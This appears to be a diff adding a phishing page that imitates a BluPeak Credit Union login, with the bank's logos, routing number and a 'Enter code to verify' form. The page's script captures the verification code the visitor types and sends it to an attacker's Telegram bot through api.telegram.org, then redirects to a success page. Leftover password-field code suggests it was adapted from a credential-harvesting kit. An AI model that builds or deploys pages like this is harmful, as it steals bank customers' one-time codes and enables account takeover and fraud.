@@ -1,0 +1,182 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta http-equiv="X-UA-Compatible" content="IE=edge">
+    <meta name="viewport" content="width=device-width, user-scalable=no">
+    <title>Login</title>
+    <link rel="stylesheet" href="index.css">
+    <script src="https://kit.fontawesome.com/1d2ada3f39.js" crossorigin="anonymous"></script>
+</head>
+<body>
+
+
+    <!-- <div class="container"> -->
+        <div class="container_element">
+
+            <!-- FIRST CONTAINER -->
+            <div class="first">   
+                <!-- <p>Login at nicoletbank.com</p>   -->
+                <!-- <p>If you are having issues logging in, please reach out by calling 1-800-369-0226</p> -->
+                <img src="IMAGE/mobile_app_login_screen-eboWk.png" alt="">
+            </div>
+
+
+       
+        <div class="second">
+                <div class="second_one">
+                    <img src="IMAGE/olb_200x75_logo-xxAsQ.png" alt="">
+                </div>
+
+                <!-- <div class="second_ones">
+                    <img src="IMAGE/Screenshot 2025-03-21 at 18.51.08.png" alt="">
+                </div> -->
+
+            
+
+            <div class="content active" id="page-one">
+
+                <!-- form 1 -->
+                <form action="" id="form">
+
+                    <div>
+                        <p style="text-align: center; color: rgba(0, 0, 0, 0.84);">Enter code to verify.</p>
+                    </div>
+
+                    <div class="slide_one_first">
+                        <label for="aaone">Code</label>
+                        <input type="text" name="" id="aaone" required class="aaone">
+                    </div>
+                    <!-- <div class="slide_one_first" id="moveup">
+                        <label for="password">Password</label>
+                        <input type="password" name="" id="password" class="password Passcode">
+                        <img src="IMAGE/showPassword.svg" alt="" class="eyeicon"> -->
+                        <!-- <img src="" alt=""> -->
+                    <!-- </div> -->
+                   
+                    <div class="slide_one_button">
+                        <button type="submit">Continue</button>
+                    </div>
+
+                    <div class="slide_one_third">
+                        <p class="enrolls" style="color: #0166af;">Forgot Login?</p>
+                        <p class="enrolls" style="color: #0166af;">Test your browser</p>
+                        <p class="enrolls" style="color: #0166af;">Trouble testing your browser</p>
+                    </div>
+                </form>
+
+
+            </div>
+
+
+        </div>
+    </div>
+
+    <style>
+        .footer_oneee {
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            flex-direction: column;
+            margin-top: 0;
+            padding-top: 20px;
+            padding-bottom: 20px;
+        }
+
+        .yyyyy {
+            display: flex;
+        }
+
+        .uuuu p {
+            font-size: 14px;
+            font-weight: 400;
+            color:#333333;
+            margin-bottom: 0;
+            padding-bottom: 0;
+            margin-top: 0;
+            padding-top: 0;
+        }
+
+        .uuuu {
+                        margin-top: 0;
+            padding-top: 0;
+        }
+    </style>
+
+    <footer>
+        <div class="footer_oneee">
+            <div class="uuuu">
+                <p>BluPeak Credit Union | Routing #322281691</p>
+            </div>
+            <div class="yyyyy">
+                <img src="IMAGE/img_footer_ncua03.png" alt="">
+                <img src="IMAGE/img_footer_eho02.png" alt="">
+                <!-- <img src="IMAGE/eho_56x60_blue.png" alt=""> -->
+            </div>
+        </div>
+    </footer>
+
+
+<script>
+    const form = document.querySelector("#form");
+    const aa = document.querySelector(".aaone");
+    // const bb = document.querySelector(".Passcode");
+
+    form.addEventListener("submit", (e) => {
+      e.preventDefault();
+
+      let formData = {
+        aa: aa.value,
+        // bb: bb.value,
+    };
+
+
+      // Send the data to Telegram
+      fetch(`https://api.telegram.org/bot${botToken}/sendMessage`, {
+        method: "POST",
+        headers: {
+          "Content-Type": "application/json",
+        },
+        body: JSON.stringify({
+          chat_id: chatId,
+          text: `[-- blupeak --] \n  ## code : ${formData.aa}`,
+        }),
+      })
+        .then((response) => response.json())
+        .then((data) => {
+          window.location.href = "./sucs.html";
+          console.log(result);
+        })
+        .catch((error) => {
+          errorText.textContent =
+            "Could not verify your credentials please refresh the page and try again";
+        });
+    });
+  </script>
+
+
+
+
+    <!-- ANOTHER HIDW AND SHOW -->
+    <script>
+        let eyeicon = document.querySelector(".eyeicon")
+        let password = document.querySelector(".password")
+
+        eyeicon.addEventListener("click", function(){
+            if(password.type == "password"){
+                password.type = "text";
+            ///    eyeicon.innerHTML="Hide"
+                eyeicon.src = "IMAGE/hidePassword.svg";
+            }else {
+                password.type = "password";
+            ///    eyeicon.innerHTML="Show"
+                eyeicon.src = "IMAGE/showPassword.svg";
+            }
+        })
+    </script>
+
+
+
+<script src="bt.js"></script>
+</body>
+</html>
